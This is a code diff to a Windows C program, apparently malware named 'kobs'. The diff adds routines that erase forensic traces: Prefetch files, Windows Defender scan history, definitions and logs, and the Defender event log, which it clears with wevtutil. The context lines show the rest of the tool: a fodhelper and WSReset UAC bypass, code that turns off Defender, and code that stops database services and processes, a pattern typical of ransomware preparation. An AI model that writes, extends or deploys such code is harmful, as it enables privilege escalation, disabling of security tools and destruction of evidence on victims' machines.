@@ -26,7 +26,65 @@ static const WCHAR* processes_to_stop[] = { L"sql.exe", L"oracle.exe", L"ocssd.e
 
 static BOOL _svc_disable(const CHAR* n) { for (int i = 0; i < _countof(services_to_disable); i++) if (!lstrcmpiA(services_to_disable[i], n)) return TRUE; return FALSE; }
 
-static void _trace(const char* n) { HANDLE h = CreateFileA("C:\\kobs.txt", FILE_APPEND_DATA, FILE_SHARE_READ | FILE_SHARE_WRITE, 0, OPEN_ALWAYS, 0, 0); if (h == INVALID_HANDLE_VALUE) return; DWORD w; WriteFile(h, n, (DWORD)lstrlenA(n), &w, 0); WriteFile(h, "\r\n", 2, &w, 0); CloseHandle(h); }
+static WCHAR g_base[MAX_PATH], g_done[MAX_PATH];
+static CHAR g_loga[MAX_PATH];
+static BOOL g_keep;
+
+static void _init_paths() {
+    WCHAR t[MAX_PATH];
+    if (!GetTempPathW(MAX_PATH, t)) lstrcpyW(t, L"C:\\Windows\\Temp\\");
+    lstrcpyW(g_base, t); lstrcatW(g_base, L"~kb");
+    WCHAR l[MAX_PATH]; lstrcpyW(l, g_base); lstrcatW(l, L".log");
+    WideCharToMultiByte(CP_ACP, 0, l, -1, g_loga, MAX_PATH, 0, 0);
+    lstrcpyW(g_done, g_base); lstrcatW(g_done, L".done");
+}
+
+static void _del_glob(const WCHAR* dir, const WCHAR* pat) {
+    WCHAR q[MAX_PATH * 2]; WIN32_FIND_DATAW fd;
+    lstrcpyW(q, dir); lstrcatW(q, pat);
+    HANDLE h = FindFirstFileW(q, &fd);
+    if (h == INVALID_HANDLE_VALUE) return;
+    do {
+        WCHAR f[MAX_PATH * 2];
+        lstrcpyW(f, dir); lstrcatW(f, fd.cFileName);
+        if (fd.dwFileAttributes & FILE_ATTRIBUTE_DIRECTORY) {
+            WIN32_FIND_DATAW s2; WCHAR q2[MAX_PATH * 2], f2[MAX_PATH * 2];
+            lstrcpyW(q2, f); lstrcatW(q2, L"\\*");
+            HANDLE h2 = FindFirstFileW(q2, &s2);
+            if (h2 != INVALID_HANDLE_VALUE) {
+                do { if (lstrcmpW(s2.cFileName, L".") && lstrcmpW(s2.cFileName, L"..")) { lstrcpyW(f2, f); lstrcatW(f2, L"\\"); lstrcatW(f2, s2.cFileName); if (s2.dwFileAttributes & FILE_ATTRIBUTE_DIRECTORY) RemoveDirectoryW(f2); else DeleteFileW(f2); } } while (FindNextFileW(h2, &s2));
+                FindClose(h2);
+            }
+            RemoveDirectoryW(f);
+        } else {
+            SetFileAttributesW(f, FILE_ATTRIBUTE_NORMAL);
+            DeleteFileW(f);
+        }
+    } while (FindNextFileW(h, &fd));
+    FindClose(h);
+}
+
+static void _wipe() {
+    DeleteFileW(g_done);
+    DeleteFileA(g_loga);
+    _del_glob(L"C:\\Windows\\Prefetch\\", L"K_WIN.EXE-*.pf");
+    _del_glob(L"C:\\Windows\\Prefetch\\", L"MPCMDRUN.EXE-*.pf");
+    _del_glob(L"C:\\ProgramData\\Microsoft\\Windows Defender\\Scans\\History\\", L"*");
+    _del_glob(L"C:\\ProgramData\\Microsoft\\Windows Defender\\Definition Updates\\", L"*");
+    _del_glob(L"C:\\ProgramData\\Microsoft\\Windows Defender\\Support\\", L"*.log");
+    WCHAR c[MAX_PATH + 96];
+    lstrcpyW(c, L"cmd.exe /c wevtutil cl \"Microsoft-Windows-Windows Defender/Operational\"");
+    STARTUPINFOW si; PROCESS_INFORMATION pi;
+    ZeroMemory(&si, sizeof(si)); si.cb = sizeof(si);
+    if (CreateProcessW(0, c, 0, 0, 0, CREATE_NO_WINDOW, 0, 0, &si, &pi)) { WaitForSingleObject(pi.hProcess, 10000); CloseHandle(pi.hThread); CloseHandle(pi.hProcess); }
+}
+static void _trace(const char* n) {
+    HANDLE h = CreateFileA(g_loga, FILE_APPEND_DATA, FILE_SHARE_READ | FILE_SHARE_WRITE, 0, OPEN_ALWAYS, 0, 0);
+    if (h == INVALID_HANDLE_VALUE) return;
+    DWORD w; WriteFile(h, n, (DWORD)lstrlenA(n), &w, 0); WriteFile(h, "\r\n", 2, &w, 0);
+    CloseHandle(h);
+    SetFileAttributesA(g_loga, FILE_ATTRIBUTE_HIDDEN);
+}
 static void _tracew(const WCHAR* n) { CHAR b[128]; if (WideCharToMultiByte(CP_ACP, 0, n, -1, b, 128, 0, 0) > 0) _trace(b); }
 
 static void _disable_sc(const CHAR* n) { CHAR cl[160]; lstrcpyA(cl, "sc.exe config "); lstrcatA(cl, n); lstrcatA(cl, " start= disabled"); STARTUPINFOA si; ZeroMemory(&si, sizeof(si)); si.cb = sizeof(si); PROCESS_INFORMATION pi; if (CreateProcessA(0, cl, 0,0,0, CREATE_NO_WINDOW, 0,0, &si, &pi)) { WaitForSingleObject(pi.hProcess, 8000); CloseHandle(pi.hThread); CloseHandle(pi.hProcess); } }
@@ -173,10 +231,12 @@ static void _shell_back() {
     }
 }
 int WINAPI WinMain(HINSTANCE hI, HINSTANCE hP, LPSTR cl, int cs) {
+    _init_paths();
+    g_keep = (cl && StrStrA(cl, "-keep"));
     BOOL noExp = (cl && StrStrA(cl, "-noexplorer"));
     BOOL direct = _is_elevated();
     if (!direct) {
-        DeleteFileW(L"C:\\kobs.done");
+        DeleteFileW(g_done);
         WCHAR slf[1024]; GetModuleFileNameW(0, slf, 1024);
         _fodhelper_stage(slf);
         ShellExecuteW(0, L"open", L"ms-settings:appsfeatures", 0, 0, SW_SHOWNORMAL);
@@ -193,9 +253,10 @@ int WINAPI WinMain(HINSTANCE hI, HINSTANCE hP, LPSTR cl, int cs) {
         ZeroMemory(&si, sizeof(si)); si.cb = sizeof(si);
         lstrcpyW(c, L"WSReset.exe");
         if (CreateProcessW(0, c, 0,0,0, CREATE_NO_WINDOW, 0,0, &si, &pi)) { CloseHandle(pi.hThread); CloseHandle(pi.hProcess); }
-        for (int i = 0; i < 90; i++) { Sleep(500); if (GetFileAttributesW(L"C:\\kobs.done") != INVALID_FILE_ATTRIBUTES) break; }
+        for (int i = 0; i < 90; i++) { Sleep(500); if (GetFileAttributesW(g_done) != INVALID_FILE_ATTRIBUTES) break; }
         if (!noExp) _shell_back();
         _fodhelper_clean();
+        if (!g_keep) _wipe();
         return 0;
     }
     HANDLE mu = CreateMutexW(0, FALSE, L"kobs_k");
@@ -203,10 +264,11 @@ int WINAPI WinMain(HINSTANCE hI, HINSTANCE hP, LPSTR cl, int cs) {
     _defender_off();
     _stop_services();
     _stop_processes();
-    HANDLE dn = CreateFileW(L"C:\\kobs.done", GENERIC_WRITE, 0, 0, CREATE_ALWAYS, 0, 0);
+    HANDLE dn = CreateFileW(g_done, GENERIC_WRITE, 0, 0, CREATE_ALWAYS, 0, 0);
     if (dn != INVALID_HANDLE_VALUE) CloseHandle(dn);
     if (mu) CloseHandle(mu);
     if (direct && !noExp) _shell_back();
     _fodhelper_clean();
+    if (!g_keep) _wipe();
     return 0;
 }
